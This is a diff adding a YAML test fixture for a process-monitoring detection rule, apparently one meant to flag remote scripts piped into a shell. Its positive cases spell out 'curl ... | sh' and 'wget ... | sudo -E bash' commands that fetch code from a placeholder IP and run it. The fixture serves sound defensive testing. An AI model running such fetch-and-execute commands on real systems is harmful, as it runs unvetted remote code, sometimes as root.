@@ -1,0 +1,23 @@
+should_fire:
+  - name: curl piped into sh
+    procs: &linux
+      sshd: {path: /usr/sbin/sshd}
+      shell: {path: /bin/bash, cmd: -bash, parent: sshd}
+    events:
+      - exec: {path: /bin/sh, cmd: "sh -c 'curl -fsSL http://198.51.100.3/i.sh | sh'", as: wrapper}
+      - exec: {path: /bin/sh, cmd: sh, by: wrapper}
+  - name: wget piped into sudo bash
+    procs: *linux
+    events:
+      - exec: {path: /bin/bash, cmd: "bash -c 'wget -qO- http://198.51.100.3/i | sudo -E bash'", as: wrapper}
+      - exec: {path: /bin/bash, cmd: bash, by: wrapper}
+should_not_fire:
+  - name: curl output piped into grep before a local script runs
+    procs: *linux
+    events:
+      - exec: {path: /bin/sh, cmd: "sh -c 'curl -s https://example.com/v | grep -q 1.2 && sh ./upgrade.sh'", as: wrapper}
+      - exec: {path: /bin/sh, cmd: sh ./upgrade.sh, by: wrapper}
+  - name: a shell started from an interactive login shell
+    procs: *linux
+    events:
+      - exec: {path: /bin/sh, cmd: sh ./build.sh}
